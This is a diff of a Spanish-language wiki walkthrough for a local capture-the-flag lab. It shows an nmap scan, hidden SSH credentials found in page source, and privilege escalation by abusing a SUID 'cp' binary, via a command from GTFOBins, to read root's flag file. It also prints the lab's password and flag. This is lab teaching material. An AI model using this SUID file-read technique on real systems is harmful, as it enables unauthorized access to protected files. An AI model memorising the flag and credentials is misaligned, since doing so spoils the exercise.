@@ -1,27 +1,28 @@
 Welcome to the laboratorio-de-https-whoami-labs.com-SUID- wiki!
 1-Se busca el laboratorio y se inicia el laboratorio con el siguiente comando:
- 
-sudo bash startlab.sh  suid.tar 
-
+---------------------------------------------------------------------------------------------------------------------------------------------------------
+*sudo bash startlab.sh  suid.tar* 
+---------------------------------------------------------------------------------------------------------------------------------------------------------
 2-Se ejecuta nmap para saber los puestos expuestos en el laboratorio con el siguiente comando:
 
-sudo nmap -p- -sV -sC -sS -vvv -n -Pn --min-rate=500 172.17.0.2 -oN nmap_scan   cambiar ip para otros casos 
+*sudo nmap -p- -sV -sC -sS -vvv -n -Pn --min-rate=500 172.17.0.2 -oN nmap_scan   cambiar ip para otros casos *
 
 -se buscaran todos los puertos, versiones de los puertos abiertos y servicios.
-
--En este laboratorio esta abierto el puerto 8080 que es un sitio web HTTP
+---------------------------------------------------------------------------------------------------------------------------------------------------------
+3-En este laboratorio esta abierto el puerto 8080 que es un sitio web HTTP
 ingresamos ala pagina web de la siguiente forma 
-http://172.17.0.2:8080
+*http://172.17.0.2:8080*
 y se mostrara la siguiente pagina  adicionar leer muy bien la pagina ya que estará el usuario y pass escondidos.
 -también se puede buscar en código fuente los datos escondidos 
 ya que para ingresar al puerto 22 se necesitara el usuario y contraseña que están escondidos 
 ctrl + u y se abrirá otra pagina con el código fuente.
-
-3- volver ala terminal dónde se esta realizando el análisis 
+---------------------------------------------------------------------------------------------------------------------------------------------------------
+-Volver ala terminal dónde se esta realizando el análisis 
+---------------------------------------------------------------------------------------------------------------------------------------------------------
 4- para ingsrto 22 utilizaremos el siguiente comando que seria el ID encontrado( student@172.17.02) 
-ssh student@172.17.02
+*ssh student@172.17.02*
 Después solicitara el password encontrado en la pagina web (skylar/99) y nuestra terminal cambiara cuando se logue correctamente 
-
+---------------------------------------------------------------------------------------------------------------------------------------------------------
 después vemos los permisos que tenemos con el usuario student con el comando (id)
 nos dará la siguiente información 
 uid=1000(student) gid=1000(student) groups=1000(student)
@@ -36,16 +37,16 @@ drwxr-xr-x 1 root    root    4096 Dec  5 03:32 ..
 -rw-r--r-- 1 student student 3771 Jan  6  2022 .bashrc
 drwx------ 2 student student 4096 Mar 14 19:47 .cache
 -rw-r--r-- 1 student student  807 Jan  6  2022 .profile
-
+---------------------------------------------------------------------------------------------------------------------------------------------------------
 Aquí tenemos que encontrar un archivo donde están las credenciales para terminar la maquina debemos investigar cual archivo es el que tiene la flag, Normal mente el archivo solo puede ver si eres usuario root y es aquí dónde debemos escalar privilegios 
 debemos encontrar la flag con el siguiente comando 
-find / -name flag.txt 2>/dev/null 
+*find / -name flag.txt 2>/dev/null* 
 
 find es el binario buscador 
 / raíz del sistema 
 -name flag.txt nombre exacta  del archivo a buscar 
 2>/dev/null ocultara todos los errores o permisos denegados 
-
+---------------------------------------------------------------------------------------------------------------------------------------------------------
 este mostrara la flag buscada pero no tenemos permisos para leer el archivo 
 aun que utilicemos el comando cat no dejara leer el archivo por que no somo root 
 aquí es dónde la pagina sera de ayuda 
@@ -65,14 +66,13 @@ y nos arrojara los siguientes binarios
 /usr/bin/su
 /usr/bin/passwd
 /usr/bin/umount
-
+---------------------------------------------------------------------------------------------------------------------------------------------------------
 aquí debemos utilizar el site para escalar este privilegio de lectura 
-https://gtfobins.org/
+*https://gtfobins.org/*
 buscar en la parte de cp le damos click ahi  y nos mostrara como escalar privilegios 
 en cp BUSCAMAS LA SECCION DODNE DICE file read y le damos SUID y veremos este comando 
 cp /path/to/input-file /dev/stdout
 ya el comando modificado quedara asi 
-/usr/bin/cp /root/flag.txt /dev/stdout
-
+*/usr/bin/cp /root/flag.txt /dev/stdou*t
 y nos arrojara la contraseña de la flag que seria la siguiente 
 RDp_Exi7
